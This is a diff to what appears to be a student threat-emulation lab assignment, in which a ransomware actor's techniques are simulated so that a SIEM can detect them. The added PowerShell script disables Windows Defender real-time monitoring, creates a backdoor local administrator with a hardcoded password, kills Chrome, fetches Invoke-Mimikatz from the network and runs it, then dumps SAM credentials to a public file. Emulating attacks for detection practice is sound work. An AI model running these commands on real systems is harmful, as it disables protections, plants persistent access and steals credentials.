@@ -25,6 +25,40 @@ Source: https://techcrunch.com/2019/04/02/arizona-beverages-ransomware/
 ## **Deliverable 2: Create the conditions that generate the telemetry that are associated with at least three of your TTPs.  This could be logs, active processes, strange use of powershell, files, callouts to specific IPs or DNS ,hashes etc…**
 
 
+
+
+End Script:
+
+
+``#Disables Windows Defender
+``Set-MpPreference -DisableRealtimeMonitoring $true
+
+``#Creates New Admin User
+``$Username = "Attacker"
+``$Password = ConvertTo-SecureString "P@ssw0rd" -AsPlainText -Force
+``$FullName = "Hacker Man"
+``$Description = "I AM SCARY BOOOOOO"
+``$User = New-LocalUser -Name $Username -Password $Password -FullName $FullName -Description $Description
+``Add-LocalGroupMember -Group "Administrators" -Member $Username
+
+``# Stops the chrome process
+``# Get the process ID of Google Chrome
+``$chromeProcess = Get-Process -Name chrome
+``# Stop the process
+``Stop-Process -Id $chromeProcess.Id
+
+``#Uses Mimikatz to find the systems credentials and then it exports it to a file that that is public to all users (just in case the user you make has a ``hard time getting admin)
+``iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/dievus/PowerShellForPentesters/main/Tools/Invoke-Mimikatz.ps1')
+``Invoke-Mimikatz -Command token::elevate | out-null
+``Invoke-Mimikatz -Command lsadump::sam | Out-File -FilePath C:\Users\Public\Documents\file.txt
+
+
+
+
+
+
+
+
 ## **Deliverable 3: Use your chosen detection tools to identify the host, process, file or activity that flags activity by your chosen threat actor.  Dashboards in wazuh or your selected SIEM are encouraged, alternatively, canned queries with your conditions are fine too.**
 
 
